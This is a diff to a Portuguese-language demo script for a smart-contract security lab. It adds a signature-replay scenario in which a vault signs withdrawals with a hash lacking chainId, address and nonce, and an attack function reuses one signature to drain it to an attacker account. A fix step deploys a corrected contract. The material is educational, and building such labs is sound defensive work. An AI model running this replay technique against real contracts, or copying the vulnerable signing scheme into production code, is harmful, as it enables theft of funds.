@@ -112,8 +112,9 @@ init_targets() {
   TARGET[treasury]="$(addr UnprotectedTreasury)"
   TARGET[flash]="$(addr LendingPoolVulnerable)"
   TARGET[overflow]="$(addr UncheckedBatchToken)"
+  TARGET[replay]="" # idem: o cofre e implantado por quem prepara a vitima
   TARGET[proxy]=""  # sem alvo fixo: o proxy e implantado por quem prepara a vitima (opcao 1)
-  local k; for k in reentrancy txorigin treasury flash overflow proxy; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
+  local k; for k in reentrancy txorigin treasury flash overflow proxy replay; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
 }
 
 # --- 1) Preparar vitima --------------------------------------------------------
@@ -127,6 +128,8 @@ prepare() {
       send "$w" "$t" 'deposit()' --value "$v" || return 0 ;;
     txorigin) t="$(deploy src/vulnerable/TxOriginWallet.sol:TxOriginWallet "$w" "$v")" || return 0 ;;
     treasury) t="$(deploy src/vulnerable/UnprotectedTreasury.sol:UnprotectedTreasury "$w" "$v")" || return 0 ;;
+    replay) # o dev implanta o cofre com fundos; o signer (conta #6) autoriza os saques por assinatura
+      t="$(deploy src/vulnerable/SignatureReplayVault.sol:SignatureReplayVault "$w" "$v" "$(account_addr 6)")" || return 0 ;;
     proxy) # deploy do dev: logica + proxy com fundos; initialize() ainda NAO chamado (a janela do ataque)
       l="$(deploy src/vulnerable/UninitializedProxy.sol:VaultLogic "$w" 0)" || return 0
       t="$(deploy src/vulnerable/UninitializedProxy.sol:VaultProxy "$w" "$v" "$l")" || return 0 ;;
@@ -216,6 +219,33 @@ atk_proxy() {
   echo "  Proxy DEPOIS: $(eth "$p") | dono: $(owner) | atacante: $(eth "$ATTACKER")"
 }
 
+# replay_sig <cofre> <destinatario> <valor_wei>: assina (com a conta #6, o signer) a autorizacao de saque.
+# Vulneravel: hash = keccak(to, amount). Corrigido: o cofre calcula o digest com chainId, endereco e nonce.
+replay_sig() {
+  local t="$1" to="$2" amt="$3" h
+  if [ "${KIND[replay]}" = vulneravel ]; then h="$(cast keccak "$(cast concat-hex "$to" "$(cast to-uint256 "$amt")")")"
+  else h="$(cast call "$t" 'digest(address,uint256,uint256)(bytes32)' "$to" "$amt" "$(cast call "$t" 'nonce()(uint256)' --rpc-url "$RPC_URL" | awk '{print $1}')" --rpc-url "$RPC_URL")"; fi
+  cast wallet sign --no-hash --private-key "$(account_key 6)" "$h"
+}
+
+atk_replay() {
+  mark critica "Ataque: replay de assinatura" "iniciado pelo demo.sh"
+  local t="${TARGET[replay]}" amt sig i
+  [ -n "$t" ] || { echo "  Sem cofre: use 1) Preparar vitima (a wallet escolhida implanta o cofre com fundos)."; return 0; }
+  amt="$(cast to-wei 0.5)"
+  echo "  Alvo (${KIND[replay]}): $t | dev (vitima): ${VICTIM[replay]}"
+  echo "  Cofre ANTES: $(eth "$t") | atacante: $(eth "$ATTACKER")"
+  sig="$(replay_sig "$t" "$ATTACKER" "$amt")"
+  echo "  O signer (conta #6) assina UMA autorizacao: pagar 0,5 ETH ao atacante. Assinatura: ${sig:0:22}..."
+  echo "  Uso legitimo (saque #1):"
+  send "$ATTACKER_KEY" "$t" 'withdraw(address,uint256,bytes)' "$ATTACKER" "$amt" "$sig" || true
+  for i in 2 3 4 5 6 7 8 9 10 11; do
+    echo "  Replay (saque #$i) com a MESMA assinatura:"
+    send "$ATTACKER_KEY" "$t" 'withdraw(address,uint256,bytes)' "$ATTACKER" "$amt" "$sig" || break
+  done
+  echo "  Cofre DEPOIS: $(eth "$t") | atacante: $(eth "$ATTACKER")"
+}
+
 # --- 3) Corrigir: implantar a versao corrigida e migrar os fundos ---------------
 fix() {
   mark info "Correcao aplicada" "versao corrigida implantada pelo demo.sh"
@@ -242,6 +272,14 @@ fix() {
       if [ "$v" = 0 ] || ! send "$w" "$old" 'withdrawAll()'; then v=0; echo "     Nada recuperado (tarde demais?)."; fi
       echo "  2) Implanta a tesouraria corrigida (onlyOwner) com os fundos..."
       new="$(deploy src/fixed/UnprotectedTreasuryFixed.sol:UnprotectedTreasuryFixed "$w" "$v")" || return 0 ;;
+    replay)
+      [ -n "$old" ] || { echo "  Nada para corrigir: prepare a vitima primeiro (opcao 1)."; return 0; }
+      v="$(cast balance "$old" --rpc-url "$RPC_URL")"
+      echo "  1) Migracao: o signer autoriza (por assinatura) a retirada do saldo restante ($(cast format-units "$v" 18) ETH) para o dev..."
+      if [ "$v" = 0 ] || ! send "$w" "$old" 'withdraw(address,uint256,bytes)' "$w" "$v" "$(replay_sig "$old" "$w" "$v")"; then v=0; echo "     Nada recuperado (o cofre ja foi esvaziado)."; fi
+      if [ "$v" = 0 ]; then v="$(cast to-wei 5)"; echo "     Reabastecendo o cofre corrigido com 5 ETH novos, para o teste ter o que proteger."; fi
+      echo "  2) Implanta o cofre corrigido (digest com chainId + endereco + nonce)..."
+      new="$(deploy src/fixed/SignatureReplayVaultFixed.sol:SignatureReplayVaultFixed "$w" "$v" "$(account_addr 6)")" || return 0 ;;
     proxy)
       [ -n "$old" ] || { echo "  Nada para corrigir: prepare a vitima primeiro (opcao 1)."; return 0; }
       v="$(cast balance "$old" --rpc-url "$RPC_URL")"
@@ -312,6 +350,7 @@ while true; do
  4) Flash loan + oraculo   (pool de emprestimo drenado)
  5) Overflow em unchecked  (tokens criados do nada)
  6) Proxy nao inicializado (initialize() aberto)
+ 7) Replay de assinatura  (mesma assinatura, varios saques)
  r) Restaurar estado inicial (reimplanta os contratos)
  s) Sair
 ---------------------------------------
@@ -324,6 +363,7 @@ EOF
     4) submenu flash "FLASH LOAN + ORACULO" atk_flash ;;
     5) submenu overflow "OVERFLOW EM UNCHECKED" atk_overflow ;;
     6) submenu proxy "PROXY NAO INICIALIZADO" atk_proxy ;;
+    7) submenu replay "REPLAY DE ASSINATURA" atk_replay ;;
     r) restore ;;
     s) break ;;
     *) echo "Opcao invalida." ;;
